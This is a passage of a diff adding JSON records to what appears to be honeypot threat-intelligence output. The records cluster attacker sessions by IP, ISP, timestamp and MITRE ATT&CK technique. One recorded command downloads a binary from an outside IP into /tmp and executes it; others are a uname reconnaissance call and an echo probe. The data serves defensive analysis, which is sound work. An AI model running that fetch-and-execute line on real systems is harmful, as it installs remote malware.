+        "196.251.102.210"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "f19d22e46dd9e8a6",
+      "ttps": [
+        {
+          "id": "T1105",
+          "name": "Ingress Tool Transfer"
+        },
+        {
+          "id": "T1140",
+          "name": "Deobfuscate/Decode Files"
+        }
+      ],
+      "representative_commands": [
+        "cd /tmp ; curl -O http://196.251.102.210/8844 ; chmod 777 8844 ; ./8844"
+      ],
+      "members": [
+        {
+          "session_id": "IR-11598913a1e9",
+          "src_ip": "196.251.102.210",
+          "country": "DE",
+          "isp": "Secure Internet Limited",
+          "command_count": 1,
+          "timestamp": "2026-12-18T12:06:36.791014Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-020",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 500,
+      "unique_ips": [
+        "77.239.124.219"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "7ab552f01de999cb",
+      "ttps": [
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        }
+      ],
+      "representative_commands": [
+        "uname -s -v -n -r -m"
+      ],
+      "members": [
+        {
+          "session_id": "IR-222300e31068",
+          "src_ip": "77.239.124.219",
+          "country": "NL",
+          "isp": "ROCKET & MARINICA LTD",
+          "command_count": 1,
+          "timestamp": "2026-12-18T12:49:34.727998Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-021",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "196.251.102.78"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "dfe17b04a5b2e47f",
+      "ttps": [],
+      "representative_commands": [
+        "echo QZ7X"
+      ],
+      "members": [
+        {
+          "session_id": "IR-20a760d81a86",
+          "src_ip": "196.251.102.78",
+          "country": "DE",
+          "isp": "Secure Internet Limited",
+          "command_count": 1,
+          "timestamp": "2026-12-18T14:46:14.709679Z"
         }
       ]
     }
